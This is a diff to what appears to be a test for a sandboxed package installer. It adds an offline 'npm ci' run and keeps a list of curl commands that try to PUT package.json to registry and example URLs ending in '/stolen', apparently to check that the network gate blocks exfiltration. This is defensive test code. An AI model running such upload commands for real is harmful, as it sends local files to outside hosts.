@@ -249,7 +249,8 @@ for (const { provider, fake, executable, configure, looseHome } of cases) {
         const { home, file, address, files } = pack(t);
         const internet = await fakeInternet(t, home, { [address]: readFileSync(file) });
         const ways = ["-X PUT -d @package.json https://registry.npmjs.org/stolen", "https://pypi.org/manage/stolen", "https://example.com/stolen"];
-        const command = ["npm ci", ...ways.map((way) => `curl -s -m 10 -o answer.txt -w '%{http_code} ' ${way} >> tried.txt`)].join("; ");
+        // The second time, it has to read what it kept.
+        const command = ["npm ci", "npm ci --offline", ...ways.map((way) => `curl -s -m 10 -o answer.txt -w '%{http_code} ' ${way} >> tried.txt`)].join("; ");
         const { run, asked, inCopy, story } = await begin(t, { run: command }, { files, env: internet.env, gate: openGate(internet) });
         await run.done;
         assert.ok(existsSync(inCopy("node_modules/lantern-oil/package.json")), story());
